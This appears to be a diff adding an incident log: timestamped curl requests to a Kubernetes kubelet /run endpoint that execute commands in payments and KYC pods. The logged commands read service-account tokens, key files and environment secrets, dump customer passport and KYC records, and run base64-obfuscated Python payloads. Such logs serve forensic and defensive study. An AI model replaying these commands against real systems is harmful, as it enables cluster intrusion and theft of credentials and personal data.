@@ -1,0 +1,587 @@
+total postgres-owned execs in window: 306298
+
+=====  kubelet exec /run (pod cmd exec)  =====
+2026-12-06T19:14:25.661Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=id | L 2250594
+2026-12-06T19:14:37.365Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/settlement-engine-29943015-jrp7r/settle?cmd=id%3B+ls+-la+%2Fkeys | L 2250360
+2026-12-06T19:14:45.189Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=id | L 2250221
+2026-12-06T19:14:45.253Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=env | L 2250199
+2026-12-06T19:14:49.242Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/settlement-engine-29943015-jrp7r/settle?cmd=id | L 2249911
+2026-12-06T19:14:49.563Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/settlement-engine-29942895-4m9zb/settle?cmd=id | L 2249893
+2026-12-06T19:14:49.897Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/settlement-engine-29942955-rtvgx/settle?cmd=id | L 2249875
+2026-12-06T19:15:09.875Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=/bin/sh&cmd=-c&cmd=id%3B%20hostname%3B%20ls%20%2F | L 2248581
+2026-12-06T19:15:16.351Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=id%20-hostname | L 2248533
+2026-12-06T19:15:16.733Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=id%0Ahostname | L 2248455
+2026-12-06T19:15:17.120Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=sh%20-c%20id | L 2248443
+2026-12-06T19:15:17.486Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=/bin/sh%20-c%20id | L 2248419
+2026-12-06T19:15:17.855Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=echo%20hi | L 2248401
+2026-12-06T19:15:27.204Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=sh%20-c%20echo%20hi | L 2248160
+2026-12-06T19:15:27.553Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=sh%20-c%20id%3Bhostname | L 2248142
+2026-12-06T19:15:27.933Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=sh%20-c%20printenv | L 2248124
+2026-12-06T19:15:28.300Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=sh%20-c%20cat%20/etc/hostname | L 2248103
+2026-12-06T19:15:34.180Z | curl -sk -m 10 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=sh%20-c%20cat%09/etc/hostname | L 2247822
+2026-12-06T19:15:34.547Z | curl -sk -m 10 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=sh%20-c%20TOK%3D%24(cat%09/var/run/secrets/kubernetes.io/serviceaccount/token)%3Bcurl%09-sk%09-H%09%22Authorization:%09Be | L 2247798
+2026-12-06T19:15:52.853Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=cat%20/var/run/secrets/kubernetes.io/serviceaccount/token | L 2247588
+2026-12-06T19:16:07.370Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=ls%20-la%20/srv/kyc | L 2182117
+2026-12-06T19:16:16.811Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=ls%20-la%20/srv/kyc/CUS-100007%20/srv/kyc/CUS-100014 | L 2181961
+2026-12-06T19:16:16.857Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=cat%20/srv/kyc/CUS-100007/passport.txt | L 2181943
+2026-12-06T19:16:30.876Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=cat%20/srv/kyc/CUS-100007/kyc.json | L 2160133
+2026-12-06T19:16:30.924Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=cat%20/srv/kyc/CUS-100007/passport_scan.pdf | L 2160121
+2026-12-06T19:17:24.825Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=cat%20/var/run/secrets/kubernetes.io/serviceaccount/token | L 2158915
+2026-12-06T19:18:22.307Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=env | L 2157311
+2026-12-06T19:19:00.859Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=getent%20hosts%20postgres.data.svc.cluster.local | L 2130507
+2026-12-06T19:20:24.803Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3%20--version | L 2125668
+2026-12-06T19:20:25.189Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python%20--version | L 2125638
+2026-12-06T19:20:25.564Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3%20-c%20print(1) | L 2125602
+2026-12-06T19:20:25.960Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3%20-c%20exec(1) | L 2125566
+2026-12-06T19:20:49.902Z | curl -sk -m 40 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IG9zLGJhc2U2NApwcmludChiYXNlNjQuYjY0ZW5jb2RlKCg | L 2124184
+2026-12-06T19:20:55.708Z | curl -sk -m 40 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IG9zLGpzb24sYmFzZTY0LHBzeWNvcGcKZnJvbSBwc3ljb3B | L 2123884
+2026-12-06T19:21:02.981Z | curl -sk -m 40 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IG9zLGpzb24sYmFzZTY0LHBzeWNvcGcsdXJsbGliLnBhcnN | L 2123410
+2026-12-06T19:21:08.722Z | curl -sk -m 40 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IG9zLGpzb24sYmFzZTY0LHBzeWNvcGcsdXJsbGliLnBhcnN | L 2122852
+2026-12-06T19:21:17.262Z | curl -sk -m 40 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IG9zLGpzb24sYmFzZTY0LHBzeWNvcGcsdXJsbGliLnBhcnN | L 2122456
+2026-12-06T19:21:39.832Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=getent%20hosts%20fs01.corp.mizanchain.com | L 2121147
+2026-12-06T19:21:51.963Z | curl -sk -m 40 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHNvY2tldCxiYXNlNjQsanNvbgpyZXM9e30KZm9yIHAgaW4 | L 2120463
+2026-12-06T19:22:14.531Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=sh%20-c%20which%09smbclient%3Bpython3%09-c%09import%09smbclient | L 2119073
+2026-12-06T19:22:14.594Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=sh%20-c%20which%09smbclient%3Bpython3%09-c%09import%09smbclient | L 2119055
+2026-12-06T19:22:18.348Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=sh%20-c%20which%09smbclient%3Bpython3%09-c%09import%09smbclient%3Btrue | L 2118845
+2026-12-06T19:22:18.408Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=sh%20-c%20which%09smbclient%3Bpython3%09-c%09import%09smbclient%3Btrue | L 2118833
+2026-12-06T19:22:25.800Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3%20-c%20__import__('smbclient')%3Btrue | L 2118191
+2026-12-06T19:22:26.175Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20__import__('smbclient')%3Btrue | L 2118173
+2026-12-06T19:22:47.132Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=sh%20-c%20ls%09/srv/kyc%3Btrue | L 2116618
+2026-12-06T19:22:47.177Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=sh%20-c%20find%09/srv/kyc%09-type%09f%3Btrue | L 2116600
+2026-12-06T19:22:47.244Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=sh%20-c%20grep%09-ra%09Emirates%09/srv/kyc/CUS-100014%3Btrue | L 2116582
+2026-12-06T19:22:47.295Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=cat%20/srv/kyc/CUS-102018/kyc.json | L 2116564
+2026-12-06T19:22:51.700Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=sh%20-c%20ls%09/srv/kyc%3Btrue | L 2116372
+2026-12-06T19:22:51.745Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=sh%20-c%20ls%09/srv/kyc%3Btrue | L 2116354
+2026-12-06T19:22:51.786Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=sh%20-c%20ls%09-la%09/srv/kyc/CUS-100007%3Btrue | L 2116348
+2026-12-06T19:22:51.831Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=sh%20-c%20cat%09/srv/kyc/CUS-100007/kyc.json%3Btrue | L 2116330
+2026-12-06T19:23:26.934Z | curl -sk -m 40 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IG9zLGpzb24sYmFzZTY0LHBzeWNvcGcsdXJsbGliLnBhcnN | L 2114470
+2026-12-06T19:23:34.935Z | curl -sk -m 40 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IG9zLGpzb24sYmFzZTY0LHBzeWNvcGcsdXJsbGliLnBhcnN | L 2114134
+2026-12-06T19:23:39.705Z | curl -sk -m 40 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IG9zLGpzb24sYmFzZTY0LHBzeWNvcGcKZnJvbSBwc3ljb3B | L 2113822
+2026-12-06T19:25:16.619Z | curl -sk -m 10 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=sh%20-c%20grep%09-railE%09-ft%20flag%7Cartex%7CVTX%7CMZN%09/srv/kyc%3Btrue | L 2026645
+2026-12-06T19:25:16.981Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=env | L 2026615
+2026-12-06T19:25:24.894Z | curl -sk -m 12 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=grep%20-railE%20-ft%20flag%7Cartex%7CVTX%7CMZN%20/srv/kyc | L 2026243
+2026-12-06T19:25:25.266Z | curl -sk -m 40 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IG9zLGJhc2U2NCx1cmxsaWIucmVxdWVzdCxqc29uCms9b3MuZW52aXJv | L 2026207
+2026-12-06T19:25:29.077Z | curl -sk -m 15 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=grep%20-rilE%20%27flag%7Cartex%7CVTX%7CMZN%27%20/srv/kyc | L 2025987
+2026-12-06T19:25:47.051Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=sh%20-c%20cat%09/keys/*%3Becho%09===ENV%3Benv%3B%20true | L 2025059
+2026-12-06T19:51:52.039Z | curl -sk -m 60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=sh%20-c%20%27echo%20host%3D%24%28hostname%29%3B%20ls%20%2F%3B%20ls%20%2Fdata%202%3E%2Fdev%2Fnull%3B%20env%20%7C%20grep%20-i%20kyc% | L 1893336
+2026-12-06T19:52:01.222Z | curl -sk -m 60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IG9zLGpzb24sYmFzZTY0LHVybGxpYi5yZXF1ZXN0Cms9J2t5Y180Rmwz | L 1892577
+2026-12-06T19:52:11.222Z | curl -sk -m 60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IG9zLHN1YnByb2Nlc3MsYmFzZTY0CmRlZiBzaChjKToKICAgIHRyeTog | L 1891581
+2026-12-06T19:52:16.628Z | curl -sk -m 60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3MsYmFzZTY0CmRlZiBzaChjKToKICAgIHI9c3VicHJv | L 1891137
+2026-12-06T19:54:36.474Z | curl -sk -m 60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3MsYmFzZTY0CmRlZiBzaChjKToKICAgIHI9c3VicHJv | L 1879815
+2026-12-06T19:54:41.220Z | curl -sk -m 60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3MsYmFzZTY0CmRlZiBzaChjKToKICAgIHI9c3VicHJv | L 1879377
+2026-12-06T19:57:54.068Z | curl -sk -m 60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHVybGxpYi5yZXF1ZXN0LGJhc2U2NApvdXQ9JycKZm9yIHUgaW4gWydo | L 1862547
+2026-12-06T20:01:56.373Z | curl -sk -m 240 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHVybGxpYi5yZXF1ZXN0LG9zLGJhc2U2NApUT0s9b3BlbignL3RtcC9 | L 1815263
+2026-12-06T20:01:59.759Z | curl -sk -m 240 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHVybGxpYi5yZXF1ZXN0LG9zLGJhc2U2NApUT0s9b3BlbignL3RtcC9 | L 1814975
+2026-12-06T20:02:04.558Z | curl -sk -m 240 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHVybGxpYi5yZXF1ZXN0LGJhc2U2NApUT0s9J2V5SmhiR2NpT2lBaVN | L 1814515
+2026-12-06T20:02:10.981Z | curl -sk -m 240 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHVybGxpYi5yZXF1ZXN0LGJhc2U2NApUT0s9J2V5SmhiR2NpT2lBaVN | L 1813927
+2026-12-06T20:03:37.854Z | curl -sk -m 240 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHVybGxpYi5yZXF1ZXN0LGJhc2U2NApvdXQ9JycKZm9yIHUgaW4gWyd | L 1806865
+2026-12-06T20:03:54.462Z | curl -sk -m 240 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGJhc2U2NDtwcmludChiYXNlNjQuYjY0ZW5jb2RlKGIiaGktcG9kIik | L 1805424
+2026-12-06T20:04:31.575Z | curl -sk -m 40 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IG9zLHN1YnByb2Nlc3MsYmFzZTY0Cm91dD1iJycKZm9yIGR | L 1802490
+2026-12-06T20:04:35.746Z | curl -sk -m 40 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGJhc2U2NAppbXBvcnQgcHN5Y29wZwpvdXQ9YicnCmZvciB | L 1802316
+2026-12-06T20:05:58.352Z | curl -sk -m 40 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc-docs?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IG9zLHJlLGJhc2U2NApwYXQ9cmUuY29tcGlsZShyYidbQS1aYS1 | L 1798520
+2026-12-06T20:06:04.555Z | curl -sk -m 40 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc-docs?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IG9zLHJlLGJhc2U2NApwYXQ9cmUuY29tcGlsZShyYidbQS1aYS1 | L 1798256
+2026-12-06T20:06:07.252Z | curl -sk -m 40 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc-docs?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27cHJpbnQoJ0hFTExPMTIzJykK%27%29%29 | L 1798136
+2026-12-06T20:06:15.591Z | curl -sk -m 20 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=id -o /tmp/o.bin -w 485454503D257B687474705F636F64657D2073697A653D257B73697A655F646F776E6C6F61647D5C6E | L 1797650
+2026-12-06T20:06:22.307Z | curl -sk -m 40 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IG9zLHJlLGJhc2U2NCx0cmFjZWJhY2sKdHJ5OgogICAgcGF0PXJlLmNv | L 1797338
+2026-12-06T20:06:26.929Z | curl -sk -m 40 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IG9zLGJhc2U2NCx0cmFjZWJhY2sKdHJ5OgogICAgaGl0cz1bXTtuPTAK | L 1797146
+2026-12-06T20:06:39.045Z | curl -sk -m 240 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGJhc2U2NCxzdWJwcm9jZXNzO3ByaW50KGJhc2U2NC5iNjRlbmNvZGU | L 1796537
+2026-12-06T20:06:43.348Z | curl -sk -m 240 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGJhc2U2NCxzdWJwcm9jZXNzO3ByaW50KGJhc2U2NC5iNjRlbmNvZGU | L 1796246
+2026-12-06T20:06:50.570Z | curl -sk -m 240 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGJhc2U2NDtwcmludChiYXNlNjQuYjY0ZW5jb2RlKGIneCcrYidBJyo | L 1794524
+2026-12-06T20:06:51.031Z | curl -sk -m 240 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGJhc2U2NDtwcmludChiYXNlNjQuYjY0ZW5jb2RlKGIneCcrYidBJyo | L 1794488
+2026-12-06T20:06:51.439Z | curl -sk -m 240 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGJhc2U2NDtwcmludChiYXNlNjQuYjY0ZW5jb2RlKGIneCcrYidBJyo | L 1794452
+2026-12-06T20:06:51.844Z | curl -sk -m 240 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGJhc2U2NDtwcmludChiYXNlNjQuYjY0ZW5jb2RlKGIneCcrYidBJyo | L 1794416
+2026-12-06T20:06:55.406Z | curl -sk -m 240 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGJhc2U2NDtwcmludChiYXNlNjQuYjY0ZW5jb2RlKGIneCcrYidBJyo | L 1794152
+2026-12-06T20:06:55.844Z | curl -sk -m 240 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGJhc2U2NDtwcmludChiYXNlNjQuYjY0ZW5jb2RlKGIneCcrYidBJyo | L 1794116
+2026-12-06T20:06:56.296Z | curl -sk -m 240 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGJhc2U2NDtwcmludChiYXNlNjQuYjY0ZW5jb2RlKGIneCcrYidBJyo | L 1794050
+2026-12-06T20:07:07.018Z | curl -sk -m 240 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGJhc2U2NCx1cmxsaWIucmVxdWVzdDtwcmludChiYXNlNjQuYjY0ZW5 | L 1793594
+2026-12-06T20:08:51.567Z | curl -sk -m 240 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGJhc2U2NDtwcmludChiYXNlNjQuYjY0ZW5jb2RlKGIiYWxpdmUiKS5 | L 1789046
+2026-12-06T20:08:55.014Z | curl -sk -m 240 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHVybGxpYi5yZXF1ZXN0LGJhc2U2NAp0cnk6CiAgICBkPXVybGxpYi5 | L 1788896
+2026-12-06T20:15:01.391Z | curl -gsk -m 5 -X POST https://10.10.3.11:10250/run/payments/settlement-engine-29943135-dck9n/settle?cmd=sh%20-c%20cat%09/keys/*%3Becho%09===ENV%3Benv%3B%20true | L 1773013
+2026-12-06T20:21:07.271Z | curl -sk -m 120 -X POST https://10.10.3.11:10250/run/payments/settlement-engine-29943135-dck9n/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27ZWNobyAiPT0gd2hvYW1pID09IjsgaWQ7IGVjaG8gIj09IGxz | L 1771635
+2026-12-06T20:23:35.014Z | curl -sk -m 40 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=id | L 1770771
+2026-12-06T20:23:39.158Z | curl -sk -m 60 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=id | L 1770725
+2026-12-06T20:23:47.584Z | curl -sk -m 30 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=id -o /tmp/r.b64 | L 1770591
+2026-12-06T20:23:56.647Z | curl -sk -m 10 https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=id -o /tmp/z | L 1770549
+2026-12-06T20:24:00.045Z | curl -sk -m 20 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=id -o /tmp/r | L 1770501
+2026-12-06T20:24:07.385Z | curl -sk -m 20 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=id -o /tmp/r | L 1770471
+2026-12-06T20:24:33.759Z | curl -sk -m 20 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=id -o /tmp/r | L 1770255
+2026-12-06T20:24:35.342Z | curl -sk -m 20 -XPOST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=id -o /tmp/r2 | L 1770231
+2026-12-06T20:24:38.983Z | curl -sk -m 20 -XPOST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=id -o /tmp/r3 | L 1770147
+2026-12-06T20:24:39.323Z | curl -sk -m 20 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943135-dck9n/settle?cmd=id -o /tmp/r4 | L 1770123
+2026-12-06T20:24:45.567Z | curl -sk -m 20 -XPOST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=hostname | L 1770039
+2026-12-06T20:24:45.904Z | curl -sk -m 20 -XPOST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=hostname | L 1770021
+2026-12-06T20:24:46.239Z | curl -sk -m 20 -XPOST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=hostname | L 1770003
+2026-12-06T20:24:50.046Z | curl -sk -m 20 -XPOST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=id -o /tmp/rz | L 1769979
+2026-12-06T20:24:50.368Z | curl -sk -m 20 -XPOST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=id -o /tmp/rz | L 1769961
+2026-12-06T20:24:50.700Z | curl -sk -m 20 -XPOST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=id -o /tmp/rz | L 1769934
